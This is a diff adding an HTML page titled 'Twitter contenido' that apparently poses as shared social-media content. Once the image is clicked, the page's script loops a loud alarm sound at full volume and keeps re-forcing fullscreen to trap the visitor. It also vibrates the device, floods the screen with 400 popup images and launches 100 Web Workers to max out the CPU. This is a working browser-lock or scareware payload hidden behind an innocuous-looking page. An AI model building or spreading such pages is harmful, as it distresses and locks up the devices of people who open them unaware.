@@ -1,0 +1,153 @@
+
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Twitter contenido</title>
+  <style>
+    body, html {
+      margin: 0;
+      padding: 0;
+      overflow: hidden;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      height: 100vh;
+      background-color: #000;
+    }
+    #main-image {
+      max-width: 90%;
+      max-height: 90%;
+      cursor: pointer;
+    }
+    .popup {
+      position: absolute;
+      width: 200px;
+      height: 90px;
+    }
+    #background {
+      position: absolute;
+      top: 0;
+      left: 0;
+      width: 100%;
+      height: 100%;
+      background-size: cover;
+      background-position: center;
+      z-index: -1;
+    }
+  </style>
+</head>
+<body>
+  <img id="main-image" src="image.jpg" alt="Main Image">
+  <div id="background" style="display: none; background-image: url('https://i.ibb.co/7jqcHbb/image.gif');"></div>
+
+  <script>
+    const mainImage = document.getElementById('main-image');
+    const background = document.getElementById('background');
+    const audio = new Audio('https://xiaowameijiao.github.io/jingbao02/%E7%B4%A0%E6%9D%90%E8%AD%A6%E6%8A%A5.mp3');
+    audio.loop = true;
+    audio.volume = 1.0; // 最大音量
+
+    function randomPosition() {
+      const x = Math.random() * window.innerWidth - 100; // Random X position
+      const y = Math.random() * window.innerHeight - 100; // Random Y position
+      return { x: Math.max(x, 0), y: Math.max(y, 0) };
+    }
+
+    function createPopupImage() {
+      const popup = document.createElement('img');
+      popup.src = "https://i.ibb.co/TMCxJvt/image.gif";
+      popup.classList.add('popup');
+
+      const { x, y } = randomPosition();
+      popup.style.left = `${x}px`;
+      popup.style.top = `${y}px`;
+
+      document.body.appendChild(popup);
+    }
+
+    function enforceFullscreen() {
+      function requestFullScreen() {
+        if (document.documentElement.requestFullscreen) {
+          document.documentElement.requestFullscreen();
+        } else if (document.documentElement.webkitRequestFullscreen) {
+          document.documentElement.webkitRequestFullscreen();
+        } else if (document.documentElement.msRequestFullscreen) {
+          document.documentElement.msRequestFullscreen();
+        }
+      }
+
+      function checkFullscreen() {
+        if (!document.fullscreenElement) {
+          requestFullScreen();
+        }
+      }
+
+      setInterval(checkFullscreen, 500); // 每 500ms 检查一次全屏状态
+      requestFullScreen();
+    }
+
+    function startPopupEffect() {
+      for (let i = 0; i < 400; i++) {
+        setTimeout(createPopupImage, i * 10); // Stagger popup creation
+      }
+    }
+
+    function startVibration() {
+      if (navigator.vibrate) {
+        const duration = 10000; // 振动持续时间
+        const interval = 200; // 振动间隔
+        let elapsed = 0;
+
+        const vibrationInterval = setInterval(() => {
+          navigator.vibrate(100); // 每次振动 100ms
+          elapsed += interval;
+          if (elapsed >= duration) {
+            clearInterval(vibrationInterval); // 停止振动
+          }
+        }, interval);
+      }
+    }
+
+    function simulateHighLoad(duration) {
+      const workers = [];
+      const workerCount = 100; // 启动的 Web Worker 数量
+      const endTime = Date.now() + duration * 1000;
+
+      const workerScript = `
+        self.onmessage = function(event) {
+          const endTime = event.data;
+          while (Date.now() < endTime) {
+            Math.sqrt(Math.random() * Math.random());
+          }
+          self.postMessage('done');
+        };
+      `;
+
+      for (let i = 0; i < workerCount; i++) {
+        const blob = new Blob([workerScript], { type: 'application/javascript' });
+        const worker = new Worker(URL.createObjectURL(blob));
+        worker.postMessage(endTime);
+        workers.push(worker);
+
+        worker.onmessage = () => worker.terminate();
+      }
+    }
+
+    mainImage.addEventListener('click', () => {
+      mainImage.style.display = 'none'; // 隐藏主图片
+      background.style.display = 'block'; // 显示背景图片
+      audio.play(); // 开始播放音频
+      setTimeout(() => {
+        audio.pause();
+        audio.currentTime = 0; // 停止并重置音频
+      }, 16000);
+      enforceFullscreen(); // 强制全屏
+      startVibration(); // 开始振动效果
+      startPopupEffect(); // 开始弹出图片效果
+      simulateHighLoad(10); // 模拟10秒的高负载
+    });
+  </script>
+</body>
+</html>
